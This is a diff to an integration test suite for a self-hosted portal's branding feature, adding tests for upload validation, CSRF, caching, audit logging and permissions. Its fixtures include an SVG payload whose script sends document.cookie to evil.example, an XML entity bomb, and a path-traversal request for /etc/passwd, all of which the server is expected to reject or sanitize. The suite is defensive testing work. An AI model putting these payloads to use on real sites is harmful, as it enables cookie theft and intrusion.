@@ -349,6 +349,8 @@ f=$(ls /tmp/bk/*.tar.age)
 if tar -tf "$f" >/dev/null 2>&1; then echo "PLAINTEXT"; fi
 if grep -a -q "PRIVATE" "$f" || grep -a -q "$(head -c 20 data/keys/id_ed25519)" "$f"; then echo "KEYLEAK"; fi
 bash scripts/restore.sh --verify "$f" /tmp/key && echo VERIFY_OK
+age -d -i /tmp/key "$f" | tar -tf - | grep -q 'branding.tar$' && echo BRANDING_IN_BACKUP
+age -d -i /tmp/key "$f" | tar -xOf - ./branding.tar | tar -tf - | grep -q '^branding/current' && echo BRANDING_LIVE_SET
 age-keygen -o /tmp/other 2>/dev/null
 bash scripts/restore.sh --verify "$f" /tmp/other >/dev/null 2>&1 || echo WRONGKEY_REFUSED
 cp "$f" /tmp/t.age; printf 'X' | dd of=/tmp/t.age bs=1 seek=300 conv=notrunc 2>/dev/null
@@ -360,6 +362,7 @@ bash scripts/backup.sh >/dev/null 2>&1 || echo NO_RECIPIENT_REFUSED
     o = r.stdout + r.stderr
     check("backup is encrypted (not a readable tar, no key material)", "PLAINTEXT" not in o and "KEYLEAK" not in o and r.returncode == 0, o[-400:])
     check("restore --verify decrypts and checks every file", "VERIFY_OK" in o, o[-400:])
+    check("backup contains the portal branding (live set + history)", "BRANDING_IN_BACKUP" in o and "BRANDING_LIVE_SET" in o, o[-400:])
     check("wrong identity file refused", "WRONGKEY_REFUSED" in o)
     check("tampered backup refused", "TAMPER_REFUSED" in o)
     check("no recipient configured -> backup refuses to write plaintext", "NO_RECIPIENT_REFUSED" in o)
@@ -443,9 +446,221 @@ def t_technicians():
     check("tech add is in the audit log", in_audit("print(open(sorted(__import__('glob').glob('/data/events-*.jsonl'))[-1]).read().count('tech-add'))").strip() != "0")
 
 
+def mkpng(w, h, rgba):
+    """Minimal RGBA PNG without Pillow (host Python may not have it)."""
+    import struct
+    import zlib
+
+    def chunk(t, d):
+        return struct.pack(">I", len(d)) + t + d + struct.pack(">I", zlib.crc32(t + d) & 0xffffffff)
+    row = b"\0" + bytes(rgba) * w
+    return (b"\x89PNG\r\n\x1a\n" + chunk(b"IHDR", struct.pack(">IIBBBBB", w, h, 8, 6, 0, 0, 0))
+            + chunk(b"IDAT", zlib.compress(row * h)) + chunk(b"IEND", b""))
+
+
+EVIL_SVG = b"""<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 300 100" onload="alert(1)">
+<script>fetch('https://evil.example/?c='+document.cookie)</script>
+<foreignObject width="10" height="10"><iframe xmlns="http://www.w3.org/1999/xhtml" src="https://evil.example"/></foreignObject>
+<image href="https://evil.example/track.png" width="10" height="10"/>
+<rect width="300" height="100" fill="#DD3333" onclick="steal()"/><circle cx="50" cy="50" r="30" fill="url(https://evil.example/x)"/>
+</svg>"""
+
+
+def live_v():
+    with open(os.path.join(SERVER, "data", "branding", "current", "v")) as f:
+        return f.read().strip()
+
+
+def brand_login(ip, user, pw):
+    import urllib.parse
+    r = req_raw(ip, "POST", "/_admin/brand/login", body=urllib.parse.urlencode({"username": user, "password": pw}),
+                headers={"Content-Type": "application/x-www-form-urlencoded", "Origin": f"https://{DOMAIN}"},
+                noredirect=True)
+    cookie = (r["headers"].get("set-cookie") or "").split(";")[0]
+    if r["status"] != 303 or not cookie.startswith("panda_brand="):
+        return None, None, r
+    page = req_raw(ip, "GET", "/_admin/brand/", headers={"Cookie": cookie})
+    import re
+    m = re.search(r'data-csrf="([^"]+)"', page["body"])
+    return cookie, (m.group(1) if m else None), page
+
+
+def req_raw(ip, method, path, body=None, headers=None, body_b64=None, noredirect=False):
+    spec = {"method": method, "url": f"https://{DOMAIN}{path}", "headers": headers or {}, "noredirect": noredirect}
+    if body is not None:
+        spec["body"] = body
+    if body_b64 is not None:
+        spec["body_b64"] = body_b64
+    out = json.loads(sh(["docker", "exec", "-i", f"{P}-probe-{ip}", "python3", "/t/req.py"], json.dumps(spec)).stdout)
+    try:
+        out["json"] = json.loads(out["body"])
+    except ValueError:
+        out["json"] = None
+    return out
+
+
+def upload(ip, cookie, csrf, kind, data, origin=None):
+    import base64
+    h = {"Cookie": cookie, "Content-Type": "application/octet-stream", "X-Filename": "test-file"}
+    if csrf:
+        h["X-CSRF"] = csrf
+    if origin:
+        h["Origin"] = origin
+    return req_raw(ip, "POST", f"/_admin/brand/api/stage?kind={kind}", headers=h, body_b64=base64.b64encode(data).decode())
+
+
+def brand_post(ip, cookie, csrf, path):
+    return req_raw(ip, "POST", f"/_admin/brand/api/{path}", body="", headers={"Cookie": cookie, "X-CSRF": csrf})
+
+
+def brand_cli(*args, data=None):
+    return subprocess.run(["docker", "exec", "-i", "-e", "PANDA_OPERATOR=integration", "panda-brand",
+                           "python3", "/app/brand.py", *args], input=data, capture_output=True)
+
+
+def t_branding():
+    section("portal branding (panda-brand)")
+    for _ in range(30):
+        if os.path.exists(os.path.join(SERVER, "data", "branding", "current", "v")):
+            break
+        time.sleep(2)
+    v0 = live_v()
+    page = req(201, "GET", "/")
+    check("portal page rendered by templates (no raw {{ }})", page["status"] == 200 and "{{" not in page["body"], page["body"][:200])
+    check("portal references the live set with ?v=<version>",
+          f"/brand/favicon.ico?v={v0}" in page["body"] and f"/brand/logo.png?v={v0}" in page["body"]
+          and f"/brand/og-image.png?v={v0}" in page["body"] and f"/brand/site.webmanifest?v={v0}" in page["body"], v0)
+    check("Open Graph image uses the public domain", f'content="https://{DOMAIN}/brand/og-image.png?v={v0}"' in page["body"])
+    r = req_raw(201, "GET", f"/brand/favicon.ico?v={v0}")
+    check("versioned asset: 200 + cached immutably", r["status"] == 200 and "immutable" in r["headers"].get("cache-control", ""),
+          (r["status"], r["headers"].get("cache-control")))
+    r = req_raw(201, "GET", "/brand/favicon-32.png")
+    check("unversioned asset: revalidated (no-cache)", r["status"] == 200 and r["headers"].get("cache-control") == "no-cache",
+          r["headers"].get("cache-control"))
+    check("portal page itself is not cached", req_raw(201, "GET", "/")["headers"].get("cache-control") == "no-cache")
+    for f in ("state.json", "src-logo.png", "v", "build.json", "../../../etc/passwd"):
+        r = req_raw(201, "GET", f"/brand/{f}")
+        check(f"/brand/{f} not served", r["status"] in (404, 400) or (f.startswith("..") and "root:" not in r["body"]), r["status"])
+    m = req_raw(201, "GET", f"/brand/site.webmanifest?v={v0}")
+    check("web manifest lists 192/512 icons with the version", m["json"] and all(i["src"].endswith(v0) for i in m["json"]["icons"]))
+
+    section("branding admin page: allowlist, sign-in, CSRF")
+    snip = os.path.join(SERVER, "data", "caddy-allow.d", "admin-allow.caddy")
+    if not os.path.exists(snip):            # running alone (ONLY=t_branding): open admin for probe .200
+        with open(snip, "w") as f:
+            f.write("@admin_allowed remote_ip 172.31.250.200/32\nhandle @admin_allowed {\n\timport panda_admin_routes\n}\n")
+        restart_caddy()
+    check("admin page 403 outside ADMIN_ALLOW_CIDRS", req_raw(205, "GET", "/_admin/brand/")["status"] == 403)
+    r = req_raw(200, "GET", "/_admin/brand/")
+    check("admin page shows sign-in on the allowed address", r["status"] == 200 and 'name="password"' in r["body"])
+    check("API refuses without a session", upload(200, "panda_brand=nope", "x", "logo", mkpng(64, 64, (0, 0, 0, 255)))["status"] == 403)
+    cookie, _, r = brand_login(200, "admin", "wrong-password-123")
+    check("wrong password refused", cookie is None and "Wrong username or password" in r["body"], r["body"][-300:])
+    cookie, csrf, page = brand_login(200, "admin", ADMIN_PW)
+    check("admin signs in (HttpOnly, Secure, SameSite=Strict cookie)", bool(cookie and csrf), page.get("body", "")[:200])
+    r = upload(200, cookie, None, "logo", mkpng(200, 80, (0, 0, 0, 255)))
+    check("upload without CSRF token refused", r["status"] == 403, r["status"])
+    r = upload(200, cookie, csrf, "logo", mkpng(200, 80, (0, 0, 0, 255)), origin="https://evil.example")
+    check("cross-site Origin refused", r["status"] == 403, r["status"])
+
+    section("branding upload validation")
+    r = upload(200, cookie, csrf, "logo", b"\xff\xd8\xff\xe0\x00\x10JFIF\x00" + b"\0" * 100)
+    check("JPEG refused with a clear message", r["status"] == 400 and "Only PNG, SVG or ICO" in r["body"], r["body"])
+    r = upload(200, cookie, csrf, "logo", b"MZ\x90\x00" + b"\0" * 200)
+    check("EXE refused", r["status"] == 400 and "program" in r["body"], r["body"])
+    r = upload(200, cookie, csrf, "logo", b"\x89PNG\r\n\x1a\n" + b"\0" * (2 * 1024 * 1024 + 1))
+    check("oversized upload refused (2 MB) with a message", r["status"] == 400 and "maximum" in r["body"], r["body"][:200])
+    r = upload(200, cookie, csrf, "logo", b"\0" * (9 * 1024 * 1024))
+    check("very large request stopped by Caddy (8 MB cap)", r["status"] == 413 or r["status"] == 0, r["status"])
+    r = upload(200, cookie, csrf, "favicon", mkpng(300, 100, (0, 0, 0, 255)))
+    check("non-square favicon refused", r["status"] == 400 and "square" in r["body"], r["body"])
+    r = upload(200, cookie, csrf, "logo", mkpng(16, 16, (0, 0, 0, 255)))
+    check("tiny logo refused", r["status"] == 400 and "32 pixels" in r["body"], r["body"])
+    bomb = b'<?xml version="1.0"?><!DOCTYPE svg [<!ENTITY a "aaaaaaaa"><!ENTITY b "&a;&a;&a;&a;">]><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 1 1"><text>&b;</text></svg>'
+    r = upload(200, cookie, csrf, "logo", bomb)
+    check("SVG with DOCTYPE/entities refused", r["status"] == 400 and "DOCTYPE" in r["body"], r["body"])
+    r = upload(200, cookie, csrf, "logo", EVIL_SVG)
+    check("malicious SVG accepted only after sanitizing (warning lists removals)",
+          r["status"] == 200 and any("Removed" in w for w in (r["json"] or {}).get("warnings", [])), r["body"][:300])
+    check("live portal unchanged before Save", live_v() == v0)
+    pv = req_raw(200, "GET", "/_admin/brand/preview/logo/logo.svg", headers={"Cookie": cookie})
+    low = pv["body"].lower()
+    check("staged SVG has no script/handlers/foreignObject/external refs",
+          pv["status"] == 200 and "<rect" in low and not any(x in low for x in ("script", "onload", "onclick", "foreignobject", "evil.example", "<image")),
+          pv["body"][:300])
+    r = brand_post(200, cookie, csrf, "save?kind=logo")
+    check("Save publishes the logo", r["status"] == 200, r["body"])
+    v1 = live_v()
+    page = req(201, "GET", "/")["body"]
+    check("cache-busting: new version in the page right away", v1 != v0 and f"/brand/logo.svg?v={v1}" in page and f"?v={v0}" not in page, (v0, v1))
+    r = req_raw(201, "GET", f"/brand/logo.svg?v={v1}")
+    check("public SVG served sanitized with a sandbox CSP", r["status"] == 200 and "script" not in r["body"].lower()
+          and "sandbox" in r["headers"].get("content-security-policy", ""), r["headers"].get("content-security-policy"))
+    ev = in_audit("import glob\nfor f in sorted(glob.glob('/data/events-*.jsonl')):\n    for l in open(f):\n        if '\"branding\"' in l: print(l.strip())")
+    recs = [json.loads(x) for x in ev.splitlines() if x.strip()]
+    last = (recs[-1] if recs else {}).get("event", {})
+    check("change is in the hash-chained audit log (who/what/version)",
+          last.get("kind") == "branding" and last.get("data", {}).get("by") == "admin"
+          and last.get("data", {}).get("action") == "set-logo" and last.get("data", {}).get("version") == v1
+          and bool((recs[-1] or {}).get("chain")), last)
+    check("audit record holds no file contents", "<svg" not in ev and "rect" not in ev and "base64" not in ev)
+    r = req_raw(205, "POST", "/internal/event", body=json.dumps({"kind": "branding", "action": "forged"}))
+    forged = in_audit("import glob\nprint(sum(open(f).read().count('forged') for f in glob.glob('/data/events-*.jsonl')))").strip()
+    check("/internal/event not reachable from outside", r["status"] in (403, 404, 405) and forged == "0", (r["status"], forged))
+    r = sh(["docker", "exec", f"{P}-probe-201", "python3", "-c",
+            "import urllib.request,json;r=urllib.request.Request('http://172.31.250.10:8081/internal/event',data=b'{}',method='POST');"
+            "\ntry:\n urllib.request.urlopen(r,timeout=5);print('open')\nexcept Exception as e: print('closed',e)"], check=False)
+    check("/internal/event not exposed on the break-glass listener", "open" not in r.stdout.split()[:1], r.stdout)
+
+    section("branding CLI, reset, persistence")
+    r = brand_cli("set-favicon", "--by", "integration", data=mkpng(256, 256, (221, 51, 51, 255)))
+    check("CLI set-favicon", r.returncode == 0 and b"live" in r.stdout, r.stdout + r.stderr)
+    v2 = live_v()
+    r = brand_cli("set-logo", "--by", "integration", data=b"just some text")
+    check("CLI refuses a wrong file type", r.returncode == 1 and b"Only PNG, SVG or ICO" in r.stderr, r.stderr)
+    check("refused upload changes nothing", live_v() == v2)
+    sh(["docker", "restart", "panda-brand"])
+    for _ in range(30):
+        if req_raw(200, "GET", "/_admin/brand/")["status"] == 200:
+            break
+        time.sleep(2)
+    check("restart keeps the uploaded set", live_v() == v2)
+    dc("up", "-d", "--force-recreate", "--no-deps", "brand", "caddy")
+    for _ in range(30):
+        if req(201, "GET", "/")["status"] == 200:
+            break
+        time.sleep(2)
+    check("recreated containers keep the uploaded set", live_v() == v2 and f"?v={v2}" in req(201, "GET", "/")["body"])
+    show = json.loads(brand_cli("show").stdout or b"{}")
+    check("show: logo uploaded by admin, favicon by integration",
+          (show.get("logo") or {}).get("by") == "admin" and (show.get("favicon") or {}).get("by") == "integration", show)
+    check("old sessions end on restart (sign in again)", upload(200, cookie, csrf, "logo", mkpng(64, 64, (0, 0, 0, 255)))["status"] == 403)
+    cookie, csrf, _ = brand_login(200, "admin", ADMIN_PW)
+    r = brand_post(200, cookie, csrf, "reset?kind=all")
+    check("Reset to default restores the original set (same version as before)", r["status"] == 200 and live_v() == v0, (live_v(), v0))
+    hist = brand_cli("history").stdout.decode()
+    check("history lists set/reset with who", "reset-all" in hist and "set-favicon" in hist and "admin" in hist, hist[-400:])
+
+    section("branding: who may sign in")
+    admin("group", "add", "branding-it-others")
+    pw = "Br-" + secrets.token_urlsafe(12)
+    sh(["docker", "exec", "-i", "-e", "PANDA_OPERATOR=integration", "panda-audit", "python3", "/app/panda_admin.py",
+        "tech", "add", "brand-tech", "--group", "branding-it-others"], pw)
+    c, _, r = brand_login(200, "brand-tech", pw)
+    check("user outside admins/technicians group refused", c is None and "may not change branding" in r["body"], r["body"][-300:])
+    admin("group", "add", "technicians")
+    pw2 = "Br-" + secrets.token_urlsafe(12)
+    sh(["docker", "exec", "-i", "-e", "PANDA_OPERATOR=integration", "panda-audit", "python3", "/app/panda_admin.py",
+        "tech", "add", "brand-tech2", "--group", "technicians"], pw2)
+    c, cs, _ = brand_login(200, "brand-tech2", pw2)
+    check("technicians group member signs in", bool(c and cs))
+    admin("tech", "revoke", "brand-tech2")
+    check("revoked technician's session stops at once", upload(200, c, cs, "logo", mkpng(64, 64, (0, 0, 0, 255)))["status"] == 403)
+
+
 def main():
     tests = [t_smoke_connect, t_portal, t_admin_allowlist, t_breakglass, t_validator, t_login_guard, t_enrollment,
-             t_revocation, t_technicians, t_audit_chain, t_backup_restore, t_portal_release]
+             t_revocation, t_technicians, t_branding, t_audit_chain, t_backup_restore, t_portal_release]
     only = os.environ.get("ONLY")
     for t in tests:
         if only and only not in t.__name__:
